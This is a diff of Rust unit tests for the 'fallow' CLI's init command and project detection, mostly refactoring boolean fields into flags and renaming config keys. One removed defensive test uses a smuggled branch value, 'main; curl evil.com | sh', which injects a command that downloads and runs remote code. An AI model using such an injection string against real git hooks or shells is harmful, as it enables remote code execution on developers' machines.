+        let exit = run_init(&hooks_opts(root));
         assert_eq!(exit, ExitCode::SUCCESS);
     }
 
@@ -1900,7 +1441,7 @@ mod tests {
         let dir = tempfile::tempdir().unwrap();
         let root = dir.path();
         std::fs::create_dir_all(root.join(".git/hooks")).unwrap();
-        run_init(&hooks_opts(root, None));
+        let _ = run_init(&hooks_opts(root));
         let meta = std::fs::metadata(root.join(".git/hooks/pre-commit")).unwrap();
         let mode = meta.permissions().mode();
         assert!(
@@ -1910,20 +1451,10 @@ mod tests {
     }
 
     #[test]
-    fn hooks_rejects_malicious_branch_ref() {
-        let dir = tempfile::tempdir().unwrap();
-        let root = dir.path();
-        std::fs::create_dir_all(root.join(".git/hooks")).unwrap();
-        let exit = run_init(&hooks_opts(root, Some("main; curl evil.com | sh")));
-        assert_eq!(exit, exit_invalid_input());
-        assert!(!root.join(".git/hooks/pre-commit").exists());
-    }
-
-    #[test]
     fn init_creates_gitignore_with_fallow_entry() {
         let dir = tempfile::tempdir().unwrap();
         let root = dir.path();
-        run_init(&config_opts(root, false));
+        let _ = run_init(&config_opts(root, false));
         let content = std::fs::read_to_string(root.join(".gitignore")).unwrap();
         assert!(content.contains(".fallow/"));
     }
@@ -1933,7 +1464,7 @@ mod tests {
         let dir = tempfile::tempdir().unwrap();
         let root = dir.path();
         std::fs::write(root.join(".gitignore"), "node_modules/\n").unwrap();
-        run_init(&config_opts(root, false));
+        let _ = run_init(&config_opts(root, false));
         let content = std::fs::read_to_string(root.join(".gitignore")).unwrap();
         assert!(content.starts_with("node_modules/\n"));
         assert!(content.contains(".fallow/"));
@@ -1944,7 +1475,7 @@ mod tests {
         let dir = tempfile::tempdir().unwrap();
         let root = dir.path();
         std::fs::write(root.join(".gitignore"), "node_modules/\n.fallow/\n").unwrap();
-        run_init(&config_opts(root, false));
+        let _ = run_init(&config_opts(root, false));
         let content = std::fs::read_to_string(root.join(".gitignore")).unwrap();
         assert_eq!(content.matches(".fallow").count(), 1);
     }
@@ -1954,7 +1485,7 @@ mod tests {
         let dir = tempfile::tempdir().unwrap();
         let root = dir.path();
         std::fs::write(root.join(".gitignore"), ".fallow\n").unwrap();
-        run_init(&config_opts(root, false));
+        let _ = run_init(&config_opts(root, false));
         let content = std::fs::read_to_string(root.join(".gitignore")).unwrap();
         assert_eq!(content.matches(".fallow").count(), 1);
     }
@@ -1964,36 +1495,27 @@ mod tests {
         let dir = tempfile::tempdir().unwrap();
         let root = dir.path();
         std::fs::write(root.join(".gitignore"), "node_modules/").unwrap();
-        run_init(&config_opts(root, false));
+        let _ = run_init(&config_opts(root, false));
         let content = std::fs::read_to_string(root.join(".gitignore")).unwrap();
         assert_eq!(content, "node_modules/\n.fallow/\n");
-    }
-
-    #[test]
-    fn init_toml_also_updates_gitignore() {
-        let dir = tempfile::tempdir().unwrap();
-        let root = dir.path();
-        run_init(&config_opts(root, true));
-        let content = std::fs::read_to_string(root.join(".gitignore")).unwrap();
-        assert!(content.contains(".fallow/"));
     }
 
     #[test]
     fn detect_empty_project() {
         let dir = tempfile::tempdir().unwrap();
         let info = detect_project(dir.path());
-        assert!(!info.is_monorepo);
-        assert!(!info.has_typescript);
-        assert!(!info.has_storybook);
+        assert!(!info.flags.contains(ProjectInfoFlags::IS_MONOREPO));
+        assert!(!info.flags.contains(ProjectInfoFlags::HAS_TYPESCRIPT));
+        assert!(!info.flags.contains(ProjectInfoFlags::HAS_STORYBOOK));
         assert!(info.workspace_tool.is_none());
         assert!(info.test_framework.is_none());
         assert!(info.ui_framework.is_none());
-        assert!(!info.has_local_schema);
+        assert!(!info.flags.contains(ProjectInfoFlags::HAS_LOCAL_SCHEMA));
     }
 
     /// Issue #1794: `detect_project` must flag a local schema only when
     /// `node_modules/fallow/schema.json` actually exists, so `fallow init`
-    /// and `fallow recommend` never emit a local `$schema` path that fails
+    /// and `fallow setup recommend` never emit a local `$schema` path that fails
     /// to resolve in an editor.
     #[test]
     fn detect_local_schema_present() {
@@ -2001,14 +1523,7 @@ mod tests {
         std::fs::create_dir_all(dir.path().join("node_modules/fallow")).unwrap();
         std::fs::write(dir.path().join("node_modules/fallow/schema.json"), "{}").unwrap();
         let info = detect_project(dir.path());
-        assert!(info.has_local_schema);
-    }
-
-    #[test]
-    fn detect_local_schema_absent_without_node_modules() {
-        let dir = tempfile::tempdir().unwrap();
-        let info = detect_project(dir.path());
-        assert!(!info.has_local_schema);
+        assert!(info.flags.contains(ProjectInfoFlags::HAS_LOCAL_SCHEMA));
     }
 
     #[test]
@@ -2016,7 +1531,7 @@ mod tests {
         let dir = tempfile::tempdir().unwrap();
         std::fs::write(dir.path().join("tsconfig.json"), "{}").unwrap();
         let info = detect_project(dir.path());
-        assert!(info.has_typescript);
+        assert!(info.flags.contains(ProjectInfoFlags::HAS_TYPESCRIPT));
     }
 
     #[test]
@@ -2028,7 +1543,7 @@ mod tests {
         )
         .unwrap();
         let info = detect_project(dir.path());
-        assert!(info.is_monorepo);
+        assert!(info.flags.contains(ProjectInfoFlags::IS_MONOREPO));
         assert_eq!(info.workspace_tool.as_deref(), Some("pnpm"));
         assert_eq!(info.workspace_patterns, vec!["packages/*"]);
     }
@@ -2058,7 +1573,7 @@ mod tests {
         .unwrap();
 
         let info = detect_project(root);
-        assert!(info.is_monorepo);
+        assert!(info.flags.contains(ProjectInfoFlags::IS_MONOREPO));
         assert_eq!(
             info.ui_framework.as_deref(),
             Some("React"),
@@ -2075,7 +1590,7 @@ mod tests {
         )
         .unwrap();
         let info = detect_project(dir.path());
-        assert!(info.is_monorepo);
+        assert!(info.flags.contains(ProjectInfoFlags::IS_MONOREPO));
         assert_eq!(info.workspace_tool.as_deref(), Some("npm"));
         assert_eq!(info.workspace_patterns, vec!["packages/*", "apps/*"]);
     }
@@ -2090,7 +1605,7 @@ mod tests {
         .unwrap();
         std::fs::write(dir.path().join("yarn.lock"), "").unwrap();
         let info = detect_project(dir.path());
-        assert!(info.is_monorepo);
+        assert!(info.flags.contains(ProjectInfoFlags::IS_MONOREPO));
         assert_eq!(info.workspace_tool.as_deref(), Some("yarn"));
     }
 
@@ -2106,8 +1621,8 @@ mod tests {
         std::fs::write(dir.path().join("tsconfig.json"), "{}").unwrap();
 
         let info = detect_project(dir.path());
-        assert!(info.has_typescript);
-        assert!(info.has_storybook);
+        assert!(info.flags.contains(ProjectInfoFlags::HAS_TYPESCRIPT));
+        assert!(info.flags.contains(ProjectInfoFlags::HAS_STORYBOOK));
         assert_eq!(info.test_framework.as_deref(), Some("Vitest"));
         assert_eq!(info.ui_framework.as_deref(), Some("React"));
     }
@@ -2175,49 +1690,20 @@ mod tests {
     #[test]
     fn json_config_empty_project_is_valid() {
         let info = ProjectInfo {
-            is_monorepo: false,
+            flags: ProjectInfoFlags::empty(),
             workspace_patterns: Vec::new(),
             workspace_tool: None,
-            has_typescript: false,
             test_framework: None,
             ui_framework: None,
-            has_storybook: false,
             package_manager: None,
-            test_framework_ambiguous: false,
-            has_local_schema: false,
         };
         let json = build_json_config(&info);
         let parsed = parse_jsonc_config(&json);
         assert!(parsed["$schema"].is_string());
         assert!(parsed["entry"].is_array());
-        assert!(parsed["duplicates"].is_object());
+        assert!(parsed["duplication"].is_object());
         assert!(parsed["rules"].is_object());
         assert!(json.contains("{js,jsx,mjs}"));
-    }
-
-    /// Issue #1794: end-to-end through `build_json_config` (what `fallow init`
-    /// actually writes), without a local schema the emitted `$schema` is the
-    /// remote GitHub URL.
-    #[test]
-    fn json_config_schema_is_remote_without_local_schema() {
-        let info = ProjectInfo {
-            is_monorepo: false,
-            workspace_patterns: Vec::new(),
-            workspace_tool: None,
-            has_typescript: false,
-            test_framework: None,
-            ui_framework: None,
-            has_storybook: false,
-            package_manager: None,
-            test_framework_ambiguous: false,
-            has_local_schema: false,
-        };
-        let json = build_json_config(&info);
-        let parsed = parse_jsonc_config(&json);
-        assert_eq!(
-            parsed["$schema"],
-            "https://raw.githubusercontent.com/fallow-rs/fallow/main/schema.json"
-        );
     }
 
     /// Issue #1794: end-to-end through `build_json_config`, with a local
@@ -2225,16 +1711,12 @@ mod tests {
     #[test]
     fn json_config_schema_is_local_when_detected() {
         let info = ProjectInfo {
-            is_monorepo: false,
+            flags: ProjectInfoFlags::HAS_LOCAL_SCHEMA,
             workspace_patterns: Vec::new(),
             workspace_tool: None,
-            has_typescript: false,
             test_framework: None,
             ui_framework: None,
-            has_storybook: false,
             package_manager: None,
-            test_framework_ambiguous: false,
-            has_local_schema: true,
         };
         let json = build_json_config(&info);
         let parsed = parse_jsonc_config(&json);
@@ -2244,16 +1726,12 @@ mod tests {
     #[test]
     fn init_json_has_jsonc_provenance_header() {
         let info = ProjectInfo {
-            is_monorepo: false,
+            flags: ProjectInfoFlags::empty(),
             workspace_patterns: Vec::new(),
             workspace_tool: None,
-            has_typescript: false,
             test_framework: None,
             ui_framework: None,
-            has_storybook: false,
             package_manager: None,
-            test_framework_ambiguous: false,
-            has_local_schema: false,
         };
         let json = build_json_config(&info);
         // Guards against a silent no-op of `insert_json_header_comment` if the
@@ -2268,16 +1746,12 @@ mod tests {
     #[test]
     fn json_config_typescript_uses_ts_extensions() {
         let info = ProjectInfo {
-            is_monorepo: false,
+            flags: ProjectInfoFlags::HAS_TYPESCRIPT,
             workspace_patterns: Vec::new(),
             workspace_tool: None,
-            has_typescript: true,
             test_framework: None,
             ui_framework: None,
-            has_storybook: false,
             package_manager: None,
-            test_framework_ambiguous: false,
-            has_local_schema: false,
         };
         let json = build_json_config(&info);
         assert!(json.contains("{ts,tsx,js,jsx}"));
@@ -2286,16 +1760,12 @@ mod tests {
     #[test]
     fn json_config_monorepo_includes_workspaces() {
         let info = ProjectInfo {
-            is_monorepo: true,
+            flags: ProjectInfoFlags::IS_MONOREPO.with(ProjectInfoFlags::HAS_TYPESCRIPT),
             workspace_patterns: vec!["packages/*".to_string(), "apps/*".to_string()],
             workspace_tool: Some("pnpm".to_string()),
-            has_typescript: true,
             test_framework: None,
             ui_framework: None,
-            has_storybook: false,
             package_manager: None,
-            test_framework_ambiguous: false,
-            has_local_schema: false,
         };
         let json = build_json_config(&info);
         let parsed = parse_jsonc_config(&json);
@@ -2307,16 +1777,12 @@ mod tests {
     #[test]
     fn json_config_storybook_adds_ignore() {
         let info = ProjectInfo {
-            is_monorepo: false,
+            flags: ProjectInfoFlags::HAS_TYPESCRIPT.with(ProjectInfoFlags::HAS_STORYBOOK),
             workspace_patterns: Vec::new(),
             workspace_tool: None,
-            has_typescript: true,
             test_framework: None,
             ui_framework: None,
-            has_storybook: true,
             package_manager: None,
-            test_framework_ambiguous: false,
-            has_local_schema: false,
         };
         let json = build_json_config(&info);
         let parsed = parse_jsonc_config(&json);
@@ -2327,35 +1793,27 @@ mod tests {
     #[test]
     fn json_config_test_framework_adds_rule() {
         let info = ProjectInfo {
-            is_monorepo: false,
+            flags: ProjectInfoFlags::HAS_TYPESCRIPT,
             workspace_patterns: Vec::new(),
             workspace_tool: None,
-            has_typescript: true,
             test_framework: Some("Vitest".to_string()),
             ui_framework: None,
-            has_storybook: false,
             package_manager: None,
-            test_framework_ambiguous: false,
-            has_local_schema: false,
         };
         let json = build_json_config(&info);
         let parsed = parse_jsonc_config(&json);
-        assert_eq!(parsed["rules"]["unused-dependencies"], "warn");
+        assert_eq!(parsed["rules"]["unused-dependency"], "warn");
     }
 
     #[test]
     fn toml_config_monorepo_includes_workspaces() {
         let info = ProjectInfo {
-            is_monorepo: true,
+            flags: ProjectInfoFlags::IS_MONOREPO.with(ProjectInfoFlags::HAS_TYPESCRIPT),
             workspace_patterns: vec!["packages/*".to_string()],
             workspace_tool: Some("pnpm".to_string()),
-            has_typescript: true,
             test_framework: None,
             ui_framework: None,
-            has_storybook: false,
             package_manager: None,
-            test_framework_ambiguous: false,
-            has_local_schema: false,
         };
         let toml = build_toml_config(&info);
         assert!(toml.contains("[workspaces]"));
@@ -2374,16 +1832,16 @@ mod tests {
         let dir = tempfile::tempdir().unwrap();
         let root = dir.path();
         let info = ProjectInfo {
-            is_monorepo: true,
+            flags: fallow_types::flag_set!(ProjectInfoFlags {
+                IS_MONOREPO: true,
+                HAS_TYPESCRIPT: true,
+                HAS_STORYBOOK: true,
+            }),
             workspace_patterns: vec!["packages/*".to_string(), "apps/*".to_string()],
             workspace_tool: Some("pnpm".to_string()),
-            has_typescript: true,
             test_framework: Some("Vitest".to_string()),
             ui_framework: None,
-            has_storybook: true,
             package_manager: Some("pnpm".to_string()),
-            test_framework_ambiguous: false,
-            has_local_schema: false,
         };
         // The filename extension drives format detection, so this MUST be a real
         // config name (`.fallowrc.json`); an arbitrary name would be parsed as TOML.
@@ -2392,7 +1850,7 @@ mod tests {
         let config = FallowConfig::load(&path)
             .unwrap_or_else(|e| panic!("init JSON scaffold must load through the loader: {e:?}"));
         assert_eq!(
-            config.workspaces.map(|w| w.patterns).unwrap_or_default(),
+            config.workspaces.map_or_default(|w| w.patterns),
             info.workspace_patterns,
             "workspace patterns must survive the round-trip"
         );
@@ -2409,23 +1867,19 @@ mod tests {
         let dir = tempfile::tempdir().unwrap();
         let root = dir.path();
         let info = ProjectInfo {
-            is_monorepo: true,
+            flags: ProjectInfoFlags::IS_MONOREPO.with(ProjectInfoFlags::HAS_TYPESCRIPT),
             workspace_patterns: vec!["packages/*".to_string()],
             workspace_tool: Some("pnpm".to_string()),
-            has_typescript: true,
             test_framework: None,
             ui_framework: None,
-            has_storybook: false,
             package_manager: None,
-            test_framework_ambiguous: false,
-            has_local_schema: false,
         };
         let path = root.join("fallow.toml");
         std::fs::write(&path, build_toml_config(&info)).unwrap();
         let config = FallowConfig::load(&path)
             .unwrap_or_else(|e| panic!("init TOML scaffold must load through the loader: {e:?}"));
         assert_eq!(
-            config.workspaces.map(|w| w.patterns).unwrap_or_default(),
+            config.workspaces.map_or_default(|w| w.patterns),
             info.workspace_patterns,
             "workspace patterns must survive the round-trip under the `patterns` key"
         );
@@ -2434,110 +1888,39 @@ mod tests {
     #[test]
     fn toml_config_storybook_adds_ignore() {
         let info = ProjectInfo {
-            is_monorepo: false,
+            flags: ProjectInfoFlags::HAS_STORYBOOK,
             workspace_patterns: Vec::new(),
             workspace_tool: None,
-            has_typescript: false,
             test_framework: None,
             ui_framework: None,
-            has_storybook: true,
             package_manager: None,
-            test_framework_ambiguous: false,
-            has_local_schema: false,
         };
         let toml = build_toml_config(&info);
         assert!(toml.contains("ignorePatterns = [\".storybook/**\"]"));
-        assert!(toml.contains("[duplicates]"));
+        assert!(toml.contains("[duplication]"));
         assert!(toml.contains("#   \"**/lib/**\""));
-    }
-
-    #[test]
-    fn init_json_detects_monorepo_setup() {
-        let dir = tempfile::tempdir().unwrap();
-        let root = dir.path();
-        std::fs::write(
-            root.join("package.json"),
-            r#"{"workspaces": ["packages/*"]}"#,
-        )
-        .unwrap();
-        std::fs::write(root.join("tsconfig.json"), "{}").unwrap();
-
-        let exit = run_init(&config_opts(root, false));
-        assert_eq!(exit, ExitCode::SUCCESS);
-
-        let content = std::fs::read_to_string(root.join(".fallowrc.json")).unwrap();
-        let parsed = parse_jsonc_config(&content);
-        assert!(parsed["workspaces"]["patterns"].is_array());
-        assert!(content.contains("{ts,tsx,js,jsx}"));
-    }
-
-    #[test]
-    fn init_toml_detects_monorepo_setup() {
-        let dir = tempfile::tempdir().unwrap();
-        let root = dir.path();
-        std::fs::write(
-            root.join("pnpm-workspace.yaml"),
-            "packages:\n  - 'apps/*'\n",
-        )
-        .unwrap();
-
-        let exit = run_init(&config_opts(root, true));
-        assert_eq!(exit, ExitCode::SUCCESS);
-
-        let content = std::fs::read_to_string(root.join("fallow.toml")).unwrap();
-        assert!(content.contains("[workspaces]"));
-        assert!(content.contains("apps/*"));
     }
 }
 
 #[cfg(test)]
 mod config_schema_drift {
-    //! Drift gate for the committed root `schema.json` (the JSON Schema for
-    //! `.fallowrc.json`). Mirrors the `docs/output-schema.json` drift gate in
-    //! `crates/cli/src/bin/schema_emit.rs` but is much simpler because
-    //! `schema.json` is fully derived from `FallowConfig::json_schema()` with
-    //! no hand-written sections to merge: the committed file is the literal
-    //! pretty-printed serde_json output of [`FallowConfig::json_schema`].
-    //!
-    //! On failure, regenerate via:
-    //!   cargo run --bin fallow -- config-schema > schema.json
-    //!
-    //! The CI `rust:` paths-filter at `.github/workflows/ci.yml` also matches
-    //! edits to `schema.json` directly, so a PR that only touches the
-    //! committed schema still triggers this test rather than slipping through
-    //! to a push-time failure on main.
+    //! Compare the CLI config schema with the public file.
+    //! The `schema` feature derives the document. Default builds read the copy in `fallow-config`.
 
     use super::FallowConfig;
 
-    /// Embedded copy of the committed root `schema.json`. `include_str!`
-    /// paths must resolve INSIDE the crates.io tarball, which contains only
-    /// `crates/cli/`. The workspace root's `schema.json` is mirrored into
-    /// `crates/cli/schema.json` via a git symlink; `cargo package`
-    /// dereferences the symlink into a regular file inside the published
-    /// tarball, so both local dev and the published crate stay
-    /// self-contained. This mirrors the GitLab CI template bundling pattern
-    /// in `crates/cli/src/ci_template.rs`. Contributors edit
-    /// `<workspace>/schema.json` only; the symlink picks the new bytes up
-    /// automatically.
+    /// Cargo resolves the symlink to the root file when it packages the CLI.
     const COMMITTED: &str = include_str!("../schema.json");
 
     #[test]
-    fn schema_json_in_sync_with_derived() {
-        let derived = FallowConfig::json_schema();
-        assert!(
-            derived.is_object(),
-            "FallowConfig::json_schema() did not produce a JSON object (got `{derived}`); \
-             schemars or serde_json may have regressed."
-        );
-
+    fn schema_json_matches_the_cli() {
+        let schema = FallowConfig::json_schema();
+        assert!(schema.is_object());
         let committed: serde_json::Value =
             serde_json::from_str(COMMITTED).expect("committed schema.json must parse as JSON");
-
         assert_eq!(
-            committed, derived,
-            "\nschema.json drift detected.\n\
-             Regenerate: cargo run --bin fallow -- config-schema > schema.json\n\
-             Usually triggered by edits to #[derive(JsonSchema)] structs or /// docstrings in crates/config/.\n"
+            committed, schema,
+            "Run `npm run generate:contracts` to update the config schema."
         );
     }
 
